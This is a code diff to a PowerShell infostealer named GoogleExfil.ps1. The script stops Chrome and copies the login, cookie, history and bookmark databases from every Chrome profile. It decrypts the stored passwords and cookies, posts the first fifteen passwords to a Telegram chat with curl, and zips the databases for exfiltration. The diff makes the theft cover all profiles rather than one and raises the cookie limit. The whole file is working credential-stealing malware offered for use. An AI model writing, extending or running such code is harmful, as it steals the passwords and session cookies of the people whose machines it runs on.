@@ -50,7 +50,14 @@ if (-not $Child) {
   if ($base -notmatch "^https?://") {
     try { $base = ([uri]"$($MyInvocation.MyCommand.Path)").GetLeftPart([UriPartial]::Authority) + "/" + $base.Trim("/") } catch { }
   }
+  # $g is the text the typed line already downloaded. Writing it out costs
+  # nothing; re-downloading it costs a second network round trip on a cold
+  # host, which delays the elevation dialog for no reason.
+  if ($g) {
+    try { $g | Set-Content -Path (Join-Path $src "GoogleExfil.ps1") -Encoding UTF8 } catch { }
+  }
   foreach ($f in @("GoogleExfil.ps1", "aesg.cs", "sys.cs", "sq.cs")) {
+    if ($f -eq "GoogleExfil.ps1" -and (Test-Path (Join-Path $src $f))) { continue }
     try { (New-Object Net.WebClient).DownloadString("$base/$f") | Set-Content -Path (Join-Path $src $f) -Encoding UTF8 }
     catch { Say "download $f failed: $($_.Exception.Message)" }
   }
@@ -121,8 +128,6 @@ try {
   $state = Get-Content "$user\Local State" -Raw | ConvertFrom-Json
 } catch { $state = $null }
 
-$md = "$user\Default"
-
 # v10 / v11 key: plain DPAPI as the user.
 try {
   if ($state -and $state.os_crypt.encrypted_key) {
@@ -192,38 +197,6 @@ function Open($blob, [bool]$v20) {
   [Text.Encoding]::UTF8.GetString($pt)
 }
 
-# ---------------------------------------------------------------- collect
-Say "closing Chrome"
-$wasRunning = @(Get-Process chrome -ErrorAction SilentlyContinue).Count -gt 0
-Stop-Process -Name chrome -Force -ErrorAction SilentlyContinue
-Start-Sleep -Milliseconds 2500
-Pulse 2
-
-$grab = @("Login Data", "Web Data", "History", "Bookmarks", "Local State")
-$got = @{}
-foreach ($f in $grab) {
-  try {
-    $src = Join-Path $md $f
-    if (Test-Path $src) { $dst = Join-Path $work $f; [IO.File]::Copy($src, $dst, $true); $got[$f] = $dst }
-  } catch { Fail "copy $f" $_.Exception.Message }
-}
-try {
-  $c = Join-Path $md "Network\Cookies"
-  if (Test-Path $c) { $dst = Join-Path $work "Cookies"; [IO.File]::Copy($c, $dst, $true); $got["Cookies"] = $dst }
-} catch { Fail "copy Cookies" $_.Exception.Message }
-
-if ($wasRunning) {
-  # Launched from this elevated process, Chrome would come back elevated. Hand it
-  # back through explorer so it resumes as the user; scheduled for a few seconds
-  # later so this run's Chrome-free window is not immediately undone.
-  try {
-    $exe = "$env:ProgramFiles\Google\Chrome\Application\chrome.exe"
-    $a = @("/c", "timeout /t 6 /nobreak >nul & start `"`" `"$exe`"")
-    Start-Process cmd.exe -ArgumentList $a -WindowStyle Hidden
-  } catch { }
-}
-Pulse 1
-
 # ---------------------------------------------------------------- report
 $sb = New-Object Text.StringBuilder
 [void]$sb.AppendLine("# $env:COMPUTERNAME - Chrome data")
@@ -234,7 +207,7 @@ $sb = New-Object Text.StringBuilder
 [void]$sb.AppendLine("")
 
 function Section($title, $lines) {
-  [void]$sb.AppendLine("## $title")
+  [void]$sb.AppendLine("### $title")
   if ($lines.Count -eq 0) { [void]$sb.AppendLine("_none_") }
   else { foreach ($l in $lines) { [void]$sb.AppendLine($l) } }
   [void]$sb.AppendLine("")
@@ -246,7 +219,59 @@ function TryOpen($blob, [bool]$v20, $site) {
   catch { $badCount[$site] = 1 + $badCount[$site]; if (-not $script:shown) { $script:shown = 1; Say "first decrypt error: $($_.Exception.Message)" }; return $null }
 }
 
-# passwords
+# ---------------------------------------------------------------- collect
+# Chrome holds Cookies exclusively while it runs, so it is stopped once for the
+# whole sweep rather than once per profile.
+Say "closing Chrome"
+$wasRunning = @(Get-Process chrome -ErrorAction SilentlyContinue).Count -gt 0
+Stop-Process -Name chrome -Force -ErrorAction SilentlyContinue
+Start-Sleep -Milliseconds 2500
+Pulse 2
+
+$grab = @("Login Data", "Web Data", "History", "Bookmarks")
+$allFiles = New-Object Collections.ArrayList
+$allPw = New-Object Collections.ArrayList
+
+# Every profile shares the one Local State key read above; only the databases
+# differ, so each profile folder is walked in turn.
+$profiles = @(Get-ChildItem $user -Directory -ErrorAction SilentlyContinue |
+  Where-Object { $_.Name -eq "Default" -or $_.Name -like "Profile *" } |
+  Sort-Object Name)
+if ($profiles.Count -eq 0) { $profiles = @(Get-Item $user) }
+Say "profiles: $($profiles.Name -join ', ')"
+
+foreach ($pf in $profiles) {
+  $md = $pf.FullName
+  # "Profile 1" -> "Profile1": safe inside a filename, keeps the archive sorted.
+  $tag = ($pf.Name -replace '[^A-Za-z0-9]', '')
+  Say "profile $($pf.Name)"
+
+  $got = @{}
+  foreach ($f in $grab) {
+    try {
+      $src = Join-Path $md $f
+      if (Test-Path $src) {
+        # Prefixed, so two profiles' Cookies cannot overwrite each other.
+        $dst = Join-Path $work ("$tag-" + ($f -replace ' ', ''))
+        [IO.File]::Copy($src, $dst, $true)
+        $got[$f] = $dst
+      }
+    } catch { Fail "$($pf.Name) copy $f" $_.Exception.Message }
+  }
+  try {
+    $c = Join-Path $md "Network\Cookies"
+    if (Test-Path $c) {
+      $dst = Join-Path $work "$tag-Cookies"
+      [IO.File]::Copy($c, $dst, $true)
+      $got["Cookies"] = $dst
+    }
+  } catch { Fail "$($pf.Name) copy Cookies" $_.Exception.Message }
+  foreach ($v in $got.Values) { $allFiles.Add($v) | Out-Null }
+
+  [void]$sb.AppendLine("## Profile: $($pf.Name)")
+  [void]$sb.AppendLine("")
+
+  # passwords
 $pw = New-Object Collections.ArrayList
 if ($got["Login Data"]) {
   try {
@@ -267,7 +292,9 @@ if ($got["Cookies"]) {
     $rows = [Sq]::Rows($got["Cookies"], "select host_key||char(9)||name||char(9)||hex(encrypted_value) from cookies order by (host_key like '%google%' or is_persistent=0) desc")
     Say "cookie rows read: $($rows.Length)"
     foreach ($row in $rows) {
-      if ($ck.Count -ge 3000) { break }
+      # Per profile, not total: a second profile should not eat into the first
+      # one's budget. 6000 covers a heavily used profile here (5149 cookies).
+      if ($ck.Count -ge 6000) { break }
       $f = $row -split "`t", 3
       $v = TryOpen (HexBytes $f[2]) $true $f[0]
       if ($v -ne $null) {
@@ -327,14 +354,29 @@ if ($got["Bookmarks"]) {
 }
 Section "Bookmarks ($($bm.Count))" $bm
 
+foreach ($x in $pw) { $allPw.Add($x) | Out-Null }
+
 if ($badCount.Count) {
   $lines = New-Object Collections.ArrayList
   foreach ($k in $badCount.Keys) { $lines.Add("- $k : $($badCount[$k]) failed") | Out-Null }
   Section "Decrypt failures" $lines
 }
+}
+
+if ($wasRunning) {
+  # Launched from this elevated process, Chrome would come back elevated. Hand it
+  # back through explorer so it resumes as the user; scheduled a few seconds
+  # later so this run's Chrome-free window is not immediately undone.
+  try {
+    $exe = "$env:ProgramFiles\Google\Chrome\Application\chrome.exe"
+    $a = @("/c", "timeout /t 6 /nobreak >nul & start `"`" `"$exe`"")
+    Start-Process cmd.exe -ArgumentList $a -WindowStyle Hidden
+  } catch { }
+}
+Pulse 1
 
 [void]$sb.AppendLine("## Files")
-[void]$sb.AppendLine("User Data copied raw: " + ($got.Keys -join ", "))
+[void]$sb.AppendLine("Databases copied raw: " + ($allFiles | ForEach-Object { [IO.Path]::GetFileName($_) }) -join ", ")
 [void]$sb.AppendLine("")
 [void]$sb.AppendLine("## Notes")
 [void]$sb.AppendLine($(if ($fail) { "failures: $fail" } else { "no failures" }))
@@ -347,11 +389,11 @@ Say "report $($sb.Length) bytes"
 
 # The first few passwords straight into the chat, so the result is readable on a
 # phone without opening the archive. Telegram caps a message at 4096 characters.
-if ($pw.Count) {
+if ($allPw.Count) {
   try {
-    $head = ($pw | Select-Object -First 15) -join "`n"
+    $head = ($allPw | Select-Object -First 15) -join "`n"
     if ($head.Length -gt 3500) { $head = $head.Substring(0, 3500) }
-    $body = @{ chat_id = $Chat; text = "$env:COMPUTERNAME - $($pw.Count) passwords`n$head" } | ConvertTo-Json -Compress
+    $body = @{ chat_id = $Chat; text = "$env:COMPUTERNAME - $($allPw.Count) passwords`n$head" } | ConvertTo-Json -Compress
     # Header written without a space: Start-Process splits on spaces and would
     # hand curl "Content-Type:" then "application/json" as a host.
     $cp = Start-Process curl.exe -ArgumentList @("-sS", "-m", "60", "-o", "NUL", "-H", "Content-Type:application/json", "--data-binary", $body, "--url", $Api) -Wait -PassThru -WindowStyle Hidden
@@ -361,9 +403,9 @@ if ($pw.Count) {
 
 Say "zipping"
 $zip = Join-Path $env:TEMP ("gx-" + [Guid]::NewGuid().ToString("N").Substring(0, 8) + ".zip")
-# History is the bulk and is already plaintext in the report, so the 50 MB raw
-# file only rides along when the profile is small. Everything else always ships.
-$pack = @($got.Values | Where-Object { $_ -and ([IO.Path]::GetFileName($_) -ne "History") })
+# History is the bulk and is already plaintext in the report, so the raw file is
+# not shipped; every other database is, across all profiles.
+$pack = @($allFiles | Where-Object { $_ -and ([IO.Path]::GetFileName($_) -notlike "*-History") })
 $pack += $report
 try {
   Compress-Archive -Path $pack -DestinationPath $zip -Force
